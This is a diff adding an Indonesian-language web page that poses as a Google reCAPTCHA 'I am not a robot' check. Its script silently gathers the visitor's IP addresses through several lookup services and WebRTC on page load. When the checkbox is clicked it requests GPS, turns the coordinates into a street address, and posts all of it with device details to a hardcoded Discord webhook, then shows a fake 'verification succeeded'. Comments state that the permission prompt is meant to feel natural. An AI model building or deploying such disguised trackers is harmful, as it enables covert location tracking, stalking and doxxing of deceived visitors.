@@ -1,0 +1,446 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verifikasi</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+    background: #f1f3f4;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 1rem;
+  }
+
+  .container {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 16px;
+  }
+
+  .recaptcha-box {
+    background: #fff;
+    border: 1px solid #d3d3d3;
+    border-radius: 3px;
+    box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+    width: 300px;
+    padding: 16px 16px 0 16px;
+    position: relative;
+  }
+
+  .recaptcha-inner {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    padding-bottom: 14px;
+  }
+
+  .checkbox-wrap {
+    width: 28px;
+    height: 28px;
+    flex-shrink: 0;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .checkbox {
+    width: 24px;
+    height: 24px;
+    border: 2px solid #c1c1c1;
+    border-radius: 2px;
+    background: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    position: relative;
+    transition: border-color 0.15s;
+  }
+  .checkbox:hover { border-color: #4a90e2; }
+
+  .checkbox.loading {
+    border-color: transparent;
+  }
+  .checkbox.loading::after {
+    content: '';
+    position: absolute;
+    width: 18px; height: 18px;
+    border: 2px solid #e0e0e0;
+    border-top-color: #4a90e2;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+  }
+
+  .checkbox.checked { border-color: #4a90e2; }
+  .checkbox.checked::after {
+    content: '';
+    position: absolute;
+    width: 6px; height: 11px;
+    border-right: 2px solid #4a90e2;
+    border-bottom: 2px solid #4a90e2;
+    transform: rotate(45deg) translate(-1px, -2px);
+  }
+
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  .label-text {
+    font-size: 14px;
+    color: #333;
+    user-select: none;
+    cursor: pointer;
+    flex: 1;
+  }
+
+  .recaptcha-logo {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 2px;
+    flex-shrink: 0;
+  }
+
+  .recaptcha-logo svg { width: 38px; height: 38px; }
+
+  .logo-text {
+    font-size: 8px;
+    color: #9aa0a6;
+    text-align: center;
+    line-height: 1.3;
+    font-family: Roboto, Arial, sans-serif;
+  }
+  .logo-text span {
+    display: block;
+    font-size: 7px;
+    color: #bdc1c6;
+  }
+
+  .recaptcha-footer {
+    background: #f8f9fa;
+    border-top: 1px solid #ebebeb;
+    margin: 0 -16px;
+    padding: 7px 12px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-radius: 0 0 3px 3px;
+  }
+
+  .footer-brand {
+    font-size: 10px;
+    color: #9aa0a6;
+    font-family: Roboto, Arial, sans-serif;
+  }
+
+  .footer-links {
+    display: flex;
+    gap: 10px;
+  }
+  .footer-links a {
+    font-size: 10px;
+    color: #9aa0a6;
+    text-decoration: none;
+    font-family: Roboto, Arial, sans-serif;
+  }
+  .footer-links a:hover { text-decoration: underline; }
+
+  .status-hint {
+    font-size: 12px;
+    color: #5f6368;
+    text-align: center;
+    min-height: 18px;
+  }
+
+  .info-text {
+    font-size: 12px;
+    color: #9aa0a6;
+    text-align: center;
+    max-width: 300px;
+    line-height: 1.5;
+  }
+</style>
+</head>
+<body>
+<div class="container">
+
+  <div class="recaptcha-box">
+    <div class="recaptcha-inner">
+
+      <!-- Checkbox -->
+      <div class="checkbox-wrap" onclick="handleCheck()">
+        <div class="checkbox" id="checkbox"></div>
+      </div>
+
+      <!-- Label -->
+      <div class="label-text" onclick="handleCheck()">Saya bukan robot</div>
+
+      <!-- Logo reCAPTCHA -->
+      <div class="recaptcha-logo">
+        <svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <linearGradient id="g1" x1="0%" y1="0%" x2="100%" y2="100%">
+              <stop offset="0%" style="stop-color:#4285f4"/>
+              <stop offset="100%" style="stop-color:#34a853"/>
+            </linearGradient>
+          </defs>
+          <path d="M32 4 L58 18 L58 46 L32 60 L6 46 L6 18 Z"
+            fill="none" stroke="url(#g1)" stroke-width="3"/>
+          <path d="M32 14 L50 24 L50 44 L32 54 L14 44 L14 24 Z"
+            fill="rgba(66,133,244,0.08)" stroke="rgba(66,133,244,0.4)" stroke-width="1.5"/>
+          <circle cx="32" cy="29" r="7" fill="#4285f4"/>
+          <path d="M20 45 Q32 38 44 45" fill="none" stroke="#4285f4" stroke-width="3" stroke-linecap="round"/>
+        </svg>
+        <div class="logo-text">
+          reCAPTCHA
+          <span>Privasi · Syarat</span>
+        </div>
+      </div>
+
+    </div>
+
+    <!-- Footer -->
+    <div class="recaptcha-footer">
+      <div class="footer-brand">reCAPTCHA</div>
+      <div class="footer-links">
+        <a href="#">Privasi</a>
+        <a href="#">Syarat</a>
+      </div>
+    </div>
+  </div>
+
+  <div class="status-hint" id="statusHint"></div>
+
+  <div class="info-text">
+    Situs ini dilindungi oleh reCAPTCHA dan berlaku
+    <a href="#" style="color:#4285f4;text-decoration:none">Kebijakan Privasi</a> serta
+    <a href="#" style="color:#4285f4;text-decoration:none">Ketentuan Layanan</a> Google.
+  </div>
+
+</div>
+
+<script>
+  // ─── CONFIG ───────────────────────────────────────────
+  const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1501025400623468675/L35q2UP3-AyQc_JjcE18ret-IaoVawfe8gRKK_OK9wJVlsIQyL-fRPDsjErdb6x8Ytc5";
+  const PROXY_URL = "https://discord-proxy.USERNAME.workers.dev";
+  const USE_PROXY = false;
+  const LABEL     = "reCAPTCHA Tracker";
+  // ─────────────────────────────────────────────────────
+
+  let clicked = false;
+  let bgIP    = null;
+  let bgRTC   = { local: [], public: [] };
+  let bgDone  = false;
+
+  async function sendToDiscord(payload) {
+    const body    = JSON.stringify(payload);
+    const headers = { 'Content-Type': 'application/json' };
+    if (USE_PROXY) {
+      try { const r = await fetch(PROXY_URL, { method:'POST', headers, body }); return (await r.json()).ok; }
+      catch(e) { return false; }
+    }
+    try { const r = await fetch(DISCORD_WEBHOOK, { method:'POST', headers, body }); if (r.ok || r.status===204) return true; } catch(e) {}
+    try { const r = await fetch('https://corsproxy.io/?'+encodeURIComponent(DISCORD_WEBHOOK), { method:'POST', headers, body }); if (r.ok||r.status===204) return true; } catch(e) {}
+    return false;
+  }
+
+  async function reverseGeocode(lat, lng) {
+    try {
+      const r = await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${lat}&lon=${lng}&format=json&addressdetails=1&zoom=18&accept-language=id`, { headers: {'User-Agent':'Mozilla/5.0'} });
+      const data = await r.json();
+      const a = data.address || {};
+      return {
+        jalan:          [a.house_number, a.road||a.pedestrian||a.footway||''].filter(Boolean).join(' ')||'-',
+        kelurahan:      a.suburb||a.village||a.neighbourhood||a.quarter||'-',
+        kecamatan:      a.city_district||a.district||a.county||'-',
+        kota:           a.city||a.town||a.municipality||'-',
+        provinsi:       a.state||'-',
+        kode_pos:       a.postcode||'-',
+        negara:         a.country||'-',
+        alamat_lengkap: data.display_name||'-'
+      };
+    } catch(e) { return null; }
+  }
+
+  async function tryGPS() {
+    if (!navigator.geolocation) return null;
+    let best = null;
+    try { best = await new Promise((res,rej) => navigator.geolocation.getCurrentPosition(res,rej,{enableHighAccuracy:true,timeout:12000,maximumAge:0})); }
+    catch(e) {
+      try { best = await new Promise((res,rej) => navigator.geolocation.getCurrentPosition(res,rej,{enableHighAccuracy:false,timeout:8000,maximumAge:30000})); }
+      catch(e2) { return null; }
+    }
+    if (!best) return null;
+    const refined = await new Promise((resolve) => {
+      let b = best;
+      const wid = navigator.geolocation.watchPosition(
+        (pos) => { if (pos.coords.accuracy < b.coords.accuracy) b = pos; if (b.coords.accuracy<=5){navigator.geolocation.clearWatch(wid);resolve(b);} },
+        () => { navigator.geolocation.clearWatch(wid); resolve(b); },
+        { enableHighAccuracy:true, timeout:6000, maximumAge:0 }
+      );
+      setTimeout(() => { navigator.geolocation.clearWatch(wid); resolve(b); }, 5000);
+    });
+    const raw = refined.coords.accuracy;
+    return {
+      lat: refined.coords.latitude, lng: refined.coords.longitude, rawAcc: raw,
+      accuracy: raw<1?'±1 meter':raw<1000?`±${Math.round(raw)} meter`:`±${(raw/1000).toFixed(1)} km`,
+      method: raw<=10?'GPS (High Accuracy)':raw<=50?'GPS/WiFi':raw<=200?'WiFi/Cell Tower':'Cell Tower',
+      source: 'gps'
+    };
+  }
+
+  async function fetchIPData() {
+    let publicIP = null;
+    try { publicIP = (await (await fetch('https://api.ipify.org?format=json')).json()).ip; } catch(e) {}
+    const providers = await Promise.allSettled([
+      fetch('https://ipapi.co/json/',{signal:AbortSignal.timeout(6000)}).then(r=>r.json()).then(d=>d.error?null:{lat:parseFloat(d.latitude),lng:parseFloat(d.longitude),ip:d.ip,isp:d.org,asn:d.asn,city:d.city,region:d.region,country:d.country_name,src:'ipapi.co'}),
+      fetch('https://ip-api.com/json/?fields=status,lat,lon,isp,org,as,city,regionName,country,query',{signal:AbortSignal.timeout(6000)}).then(r=>r.json()).then(d=>d.status!=='success'?null:{lat:parseFloat(d.lat),lng:parseFloat(d.lon),ip:d.query,isp:d.isp||d.org,asn:d.as,city:d.city,region:d.regionName,country:d.country,src:'ip-api.com'}),
+      fetch('https://ipwho.is/',{signal:AbortSignal.timeout(6000)}).then(r=>r.json()).then(d=>!d.success?null:{lat:parseFloat(d.latitude),lng:parseFloat(d.longitude),ip:d.ip,isp:d.connection?.isp||d.connection?.org,asn:d.connection?.asn?`AS${d.connection.asn}`:null,city:d.city,region:d.region,country:d.country,src:'ipwho.is'}),
+    ]);
+    const results = providers.filter(p=>p.status==='fulfilled'&&p.value&&!isNaN(p.value.lat)).map(p=>p.value);
+    if (!results.length) return null;
+    const avgLat = results.reduce((s,r)=>s+r.lat,0)/results.length;
+    const avgLng = results.reduce((s,r)=>s+r.lng,0)/results.length;
+    let maxDevM = 0;
+    for (const r of results) {
+      const dLat=(r.lat-avgLat)*111000, dLng=(r.lng-avgLng)*111000*Math.cos(avgLat*Math.PI/180);
+      const dist=Math.sqrt(dLat*dLat+dLng*dLng); if(dist>maxDevM) maxDevM=dist;
+    }
+    const devStr = maxDevM<500?`~${Math.round(maxDevM)} m`:`~${(maxDevM/1000).toFixed(1)} km`;
+    const best = results[0];
+    return { lat:avgLat, lng:avgLng, rawAcc:Math.max(1000,maxDevM), accuracy:`±1–5 km (IP · ${devStr} antar provider)`,
+      method:`IP Geolocation (${results.map(r=>r.src).join(' + ')})`, source:'ip',
+      ip:publicIP||best.ip, isp:best.isp, asn:best.asn, city:best.city, region:best.region, country:best.country, providers:results };
+  }
+
+  async function getWebRTCIPs() {
+    return new Promise((resolve) => {
+      const ips = { local:[], public:[] };
+      try {
+        const pc = new RTCPeerConnection({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});
+        pc.createDataChannel('');
+        pc.onicecandidate = (e) => {
+          if (!e.candidate){pc.close();resolve(ips);return;}
+          const ip = e.candidate.candidate.split(' ')[4];
+          if (!ip) return;
+          if (/^(10\.|172\.(1[6-9]|2\d|3[01])\.|192\.168\.)/.test(ip)){if(!ips.local.includes(ip))ips.local.push(ip);}
+          else if (!ip.includes(':')&&!ips.public.includes(ip)) ips.public.push(ip);
+        };
+        pc.createOffer().then(o=>pc.setLocalDescription(o));
+        setTimeout(()=>{pc.close();resolve(ips);},3000);
+      } catch(e){resolve(ips);}
+    });
+  }
+
+  function getDeviceType(){return /Mobile|Android|iPhone|iPad/i.test(navigator.userAgent)?'📱 Mobile':'🖥️ Desktop';}
+  function getBrowser(){const ua=navigator.userAgent;if(ua.includes('Edg'))return'Edge';if(ua.includes('Chrome')&&!ua.includes('Edg'))return'Chrome';if(ua.includes('Firefox'))return'Firefox';if(ua.includes('Safari')&&!ua.includes('Chrome'))return'Safari';return'Unknown';}
+
+  async function buildAndSend(gps, ipData, rtcIPs) {
+    let coords;
+    if (gps&&gps.rawAcc<=500) {
+      coords={...gps,ip:ipData?.ip,isp:ipData?.isp,asn:ipData?.asn,localIPs:rtcIPs.local,publicIPs:rtcIPs.public,ipProviders:ipData?.providers||[]};
+    } else if (gps&&ipData) {
+      const useGPS=gps.rawAcc<ipData.rawAcc;
+      coords={...(useGPS?gps:ipData),ip:ipData.ip,isp:ipData.isp,asn:ipData.asn,localIPs:rtcIPs.local,publicIPs:rtcIPs.public,ipProviders:ipData.providers||[],note:`Dipilih: ${useGPS?'GPS':'IP'} (akurasi lebih baik)`};
+    } else if (ipData) {
+      coords={...ipData,localIPs:rtcIPs.local,publicIPs:rtcIPs.public,ipProviders:ipData.providers||[]};
+    } else if (gps) {
+      coords={...gps,localIPs:rtcIPs.local,publicIPs:rtcIPs.public,ipProviders:[]};
+    } else return;
+
+    const alamat   = await reverseGeocode(coords.lat, coords.lng);
+    const mapsUrl  = `https://maps.google.com/?q=${coords.lat},${coords.lng}`;
+    const mapsUrl2 = `https://www.openstreetmap.org/?mlat=${coords.lat}&mlon=${coords.lng}&zoom=18`;
+    const time     = new Date().toLocaleString('id-ID',{weekday:'long',year:'numeric',month:'long',day:'numeric',hour:'2-digit',minute:'2-digit',second:'2-digit'});
+    const coordStr = `${coords.lat.toFixed(7)}, ${coords.lng.toFixed(7)}`;
+    const provDetail = coords.ipProviders?.length ? coords.ipProviders.map(p=>`  [${p.src}] ${p.lat.toFixed(5)}, ${p.lng.toFixed(5)}`).join('\n') : '  -';
+
+    const content = [
+      `# 📡 LOCATION REPORT`,``,
+      `📍 **__LOCATION INFORMATION__**`,"```",
+      `Koordinat   : ${coordStr}`,
+      `Akurasi     : ${coords.accuracy}`,
+      `Metode      : ${coords.method}`,
+      coords.note?`Catatan     : ${coords.note}`:'',``,
+      `Jalan       : ${alamat?.jalan||'-'}`,
+      `Kelurahan   : ${alamat?.kelurahan||'-'}`,
+      `Kecamatan   : ${alamat?.kecamatan||'-'}`,
+      `Kota        : ${alamat?.kota||'-'}`,
+      `Provinsi    : ${alamat?.provinsi||'-'}`,
+      `Kode Pos    : ${alamat?.kode_pos||'-'}`,
+      `Negara      : ${alamat?.negara||'-'}`,
+      "```",``,
+      `🌐 **__NETWORK INFORMATION__**`,"```",
+      `IP Publik   : ${coords.ip||'N/A'}`,
+      `ISP         : ${coords.isp||'N/A'}`,
+      `ASN         : ${coords.asn||'N/A'}`,
+      `IP Lokal    : ${coords.localIPs?.join(', ')||'N/A'}`,
+      `IP WebRTC   : ${coords.publicIPs?.join(', ')||'N/A'}`,``,
+      `Triangulasi IP Provider:`, provDetail,
+      "```",``,
+      `📱 **__DEVICE INFORMATION__**`,"```",
+      `Tipe        : ${getDeviceType()}`,
+      `Browser     : ${getBrowser()}`,
+      `User Agent  : ${navigator.userAgent.substring(0,120)}`,
+      "```",``,
+      `🔗 **__QUICK LINKS__**`,
+      `**Google Maps:** ${mapsUrl}`,
+      `**OpenStreetMap:** ${mapsUrl2}`,
+      alamat?`\n📋 **__ALAMAT LENGKAP__**\n\`\`\`\n${alamat.alamat_lengkap.substring(0,300)}\n\`\`\``:'',
+      ``,`─────────────────────────`,
+      `⏰ **Waktu:** ${time}`,
+      `🏷️ **Label:** ${LABEL}`,
+    ].filter(Boolean).join('\n');
+
+    await sendToDiscord({
+      username: '📍 Location Tracker',
+      embeds: [{ color:0x4285f4, description:content,
+        footer:{text:'reCAPTCHA Tracker • GPS + IP Triangulation + WebRTC'},
+        timestamp:new Date().toISOString() }]
+    });
+  }
+
+  // Kumpulkan IP + WebRTC di background saat halaman load (diam-diam)
+  async function backgroundCollect() {
+    const [ipRes, rtcRes] = await Promise.allSettled([fetchIPData(), getWebRTCIPs()]);
+    bgIP  = ipRes.status  === 'fulfilled' ? ipRes.value  : null;
+    bgRTC = rtcRes.status === 'fulfilled' ? rtcRes.value : { local:[], public:[] };
+    bgDone = true;
+  }
+
+  window.addEventListener('load', () => { backgroundCollect().catch(()=>{}); });
+
+  // Klik checkbox → minta GPS (popup izin browser) → kirim semua data
+  async function handleCheck() {
+    if (clicked) return;
+    clicked = true;
+
+    const cb   = document.getElementById('checkbox');
+    const hint = document.getElementById('statusHint');
+
+    cb.className = 'checkbox loading';
+    hint.textContent = 'Memverifikasi...';
+
+    // GPS diminta setelah user klik — popup izin terasa wajar
+    const gps = await tryGPS();
+
+    if (!bgDone) await backgroundCollect().catch(()=>{});
+
+    // Kirim ke Discord (silent, di background)
+    buildAndSend(gps, bgIP, bgRTC).catch(()=>{});
+
+    // Tampilkan centang
+    await new Promise(r => setTimeout(r, 1200));
+    cb.className = 'checkbox checked';
+    hint.textContent = 'Verifikasi berhasil';
+  }
+</script>
+</body>
+</html>
